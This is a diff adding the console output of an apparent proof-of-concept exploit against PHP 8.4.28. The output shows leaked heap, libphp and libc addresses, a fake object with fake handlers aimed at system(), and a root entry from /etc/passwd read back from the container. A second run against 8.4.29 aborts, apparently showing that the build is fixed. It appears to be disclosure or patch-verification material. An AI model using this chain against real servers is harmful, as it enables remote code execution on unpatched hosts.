@@ -1,0 +1,19 @@
+== PHP 8.4.28 (vulnerable) ==
+[+] ce       = 0xe18556202018
+[+] box      = 0xe1855625e0e0 (ce + 0x5c0c8)
+[+] handlers = 0xe18556d0eb08
+[+] libphp   = 0xe18556730000
+[+] GOT free = 0xe185573f80e0
+[+] libc     = 0xe18557360000 (page-aligned: True)
+[+] system   = 0xe185573a92c0
+[+] fake obj = 0xe18556d26000, fake handlers = 0xe18556d26100
+[*] triggering (string)$replacement->data ...
+[!] connection ended: IncompleteRead(0 bytes read)
+[*] /tmp/p in container (first line):
+root:x:0:0:root:/root:/bin/bash
+
+== PHP 8.4.29 (fixed) ==
+  File "/Users/a2/Documents/mydemo/phpsrc/exp/bug1_q3c8/exploit.py", line 32, in <module>
+    ce = int(lines[0])
+ValueError: invalid literal for int() with base 10: ''
+[+] fixed build: no execution, request aborted at virtual() as expected
